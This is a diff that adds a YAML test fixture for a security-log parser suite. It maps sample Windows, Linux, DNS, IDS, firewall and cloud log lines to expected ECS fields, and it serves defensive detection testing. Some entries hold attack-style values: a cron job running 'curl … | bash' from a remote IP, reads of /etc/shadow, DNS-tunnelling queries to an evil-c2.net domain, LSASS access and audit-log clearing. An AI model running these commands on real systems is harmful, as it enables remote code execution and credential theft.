@@ -1,0 +1,109 @@
+# Sample-log library (SRS section 12, Gate 1): every parser is tested against real-looking
+# lines. Each entry lists the ECS fields expected for each produced event, in order.
+# "source_types" assigns a parser per line when one file mixes formats.
+- file: windows/security.xml.log
+  source_type: windows
+  expect:
+    - {event.code: "4625", event.action: logon-failed, event.outcome: failure, event.reason: bad password,
+       user.name: alice, user.domain: CORP, source.ip: 203.0.113.9, source.port: 51515,
+       winlog.logon.type: Network, host.name: DC-01.corp.local, ala.service: security,
+       "@timestamp": "2026-11-26T10:42:07.123Z"}
+    - {event.code: "1102", event.action: audit-log-cleared, user.name: alice, host.name: SRV-DB.corp.local}
+- file: windows/winlogbeat.ndjson
+  source_type: windows
+  expect:
+    - {event.code: "4624", event.outcome: success, winlog.logon.type: RemoteInteractive, source.ip: 10.0.0.12,
+       user.name: alice, winlog.logon.id: "0x8f3a2"}
+    - {event.code: "1", ala.category: process_creation, ala.service: sysmon, user.name: alice, user.domain: CORP,
+       process.name: powershell.exe, process.parent.name: WINWORD.EXE, process.pid: 6120, process.parent.pid: 5880,
+       process.entity_id: 9a1b2c3d-0001-6745-2301-000000003400,
+       process.hash.sha256: 9f914d42706fe215501044acd85a32d58aaef1419d404fddfa5d3b48f66ccd9f}
+    - {event.code: "10", ala.category: process_access, process.target.name: lsass.exe,
+       winlog.event_data.GrantedAccess: "0x1010"}
+    - {event.code: "7045", event.action: service-installed, service.name: WinUpdSvc}
+    - {event.code: "22", ala.category: dns_query, dns.question.name: agvsbg8td29ybgqtzxhmaww.t.evil-c2.net,
+       dns.question.registered_domain: evil-c2.net, dns.resolved_ip: [198.51.100.23]}
+- file: windows/flat_and_wazuh.ndjson
+  source_types: [windows, wazuh]
+  expect:
+    - {event.code: "4688", ala.category: process_creation, process.name: certutil.exe, process.pid: 6700,
+       winlog.event_data.Image: "C:\\Windows\\System32\\certutil.exe", user.name: bob}
+    - {event.code: "4625", user.name: svc_backup, source.ip: 203.0.113.9, event.kind: alert,
+       ala.external_alert.id: "60204", ala.external_alert.techniques: [T1110], agent.name: WS-07}
+- file: linux/auth.log
+  source_type: syslog
+  expect:
+    - {event.action: ssh-login-failed, event.reason: invalid user, user.name: admin, source.ip: 203.0.113.50,
+       host.name: web-01, ala.service: sshd}
+    - {event.action: ssh-login-failed, user.name: root}
+    - {event.action: ssh-login, event.outcome: success, user.name: deploy, source.port: 40100}
+    - {event.action: sudo-command, user.name: deploy, user.effective.name: root,
+       process.command_line: /bin/cat /etc/shadow}
+    - {event.action: sudo-denied, event.outcome: failure, user.name: intern}
+    - {event.action: user-account-created, user.target.name: sysupd}
+    - {event.action: added-member-to-group, group.name: sudo, user.target.name: sysupd, ala.privileged_group: true}
+    - {event.action: crontab-replace, user.name: root}
+    - {event.action: cron-job-executed, process.command_line: "curl -s http://198.51.100.7/x.sh | bash"}
+    - {event.action: su-failed, user.name: intern, user.effective.name: root, "@timestamp": "2026-11-26T10:46:00.123Z"}
+- file: linux/audit.log
+  source_type: auditd
+  expect:
+    - {event.action: executed, ala.category: process_creation, process.command_line: cat /etc/shadow,
+       user.name: deploy, user.effective.name: root, process.parent.pid: 2299, ala.native.syscall_name: execve}
+    - {event.action: opened-file, file.path: /etc/shadow, process.name: python3.12, tags: ["audit-key:shadow_read"]}
+    - {event.action: audit-config-changed, ala.audit_tamper: true}
+    - {event.action: logged-in, event.outcome: failure, user.name: root, source.ip: 203.0.113.50}
+- file: dns/servers.log
+  source_type: dns
+  expect:
+    - {dns.question.name: agvsbg8.t.evil-c2.net, dns.question.type: TXT, source.ip: 10.0.0.12,
+       destination.ip: 10.0.0.53, dns.question.subdomain: agvsbg8.t}
+    - {dns.type: answer, dns.response_code: NOERROR, dns.resolved_ip: [93.184.215.14]}
+    - {dns.response_code: NXDOMAIN, source.ip: 10.0.0.15, ala.service: unbound}
+    - {dns.question.name: login.bank-secure.co.in, dns.question.registered_domain: bank-secure.co.in}
+    - {dns.question.name: www.google.com, source.ip: 10.0.0.44, ala.service: dns-server}
+- file: network/ids.log
+  source_types: [suricata, suricata, suricata, suricata, snort, snort]
+  expect:
+    - {event.kind: alert, ala.external_alert.score: 85, ala.external_alert.techniques: [T1071],
+       tls.client.server_name: cdn.evil-c2.net, tls.client.ja3: 72a589da586844d7f0818ce684948eea}
+    - {dns.question.name: x1y2z3.t.evil-c2.net, dns.question.type: TXT}
+    - {source.bytes: 91000000, destination.port: 8443}
+    - {event.kind: alert, ala.external_alert.id: "1:2100498:7", source.ip: 10.0.0.5}
+    - {event.kind: alert, source.ip: 203.0.113.9, destination.port: 22, ala.external_alert.score: 85}
+- file: network/zeek_conn.tsv
+  source_type: zeek
+  expect:
+    - {source.ip: 10.0.0.12, destination.ip: 198.51.100.23, destination.port: 443, source.bytes: 1200,
+       network.state: SF, ala.service: conn}
+    - {destination.port: 445, network.state: REJ}
+- file: network/zeek.ndjson
+  source_type: zeek
+  expect:
+    - {dns.question.name: login.bank-secure.co.in, dns.resolved_ip: [203.0.113.66]}
+    - {ala.cleartext_credentials.username: jdoe, url.domain: login.bank-secure.co.in}
+    - {event.kind: alert, ala.external_alert.techniques: [T1046]}
+- file: network/firewall.log
+  source_type: firewall
+  expect:
+    - {event.action: firewall-deny, destination.port: 3389, source.ip: 203.0.113.77, network.tcp_flags: [SYN]}
+    - {event.action: firewall-deny, destination.port: 22, ala.product: pfsense}
+    - {event.action: firewall-deny, destination.port: 445, network.direction: inbound}
+    - {event.kind: alert, observer.product: PAN-OS, user.name: "corp\\alice", ala.external_alert.score: 80}
+- file: cloud/cloudtrail.ndjson
+  source_type: aws_cloudtrail
+  expect:
+    - {event.action: ConsoleLogin, user.name: root, ala.mfa_used: false, event.category: [authentication]}
+    - {event.action: StopLogging, user.name: alice@corp.com, user.roles: [OpsAdmin]}
+    - {event.action: AuthorizeSecurityGroupIngress, user.name: ci-bot}
+    - {event.action: CreateAccessKey, event.outcome: failure, error.code: AccessDenied}
+- file: cloud/other_cloud.ndjson
+  source_types: [azure, azure, gcp_audit, k8s_audit, aws_vpcflow]
+  expect:
+    - {event.outcome: failure, user.name: carol@corp.com, source.geo.country_iso_code: NG, error.code: "50126"}
+    - {event.action: MICROSOFT.AUTHORIZATION/ROLEASSIGNMENTS/WRITE, user.name: dave@corp.com,
+       cloud.account.id: abcd-1234}
+    - {event.action: google.logging.v2.ConfigServiceV2.DeleteSink, user.name: eve@corp.com,
+       cloud.project.id: acme-prod}
+    - {event.action: create:pods/exec, orchestrator.namespace: payments, user.name: "system:serviceaccount:ci:deployer"}
+    - {event.action: vpc-flow-accept, source.bytes: 91000000, event.duration: 900000000000}
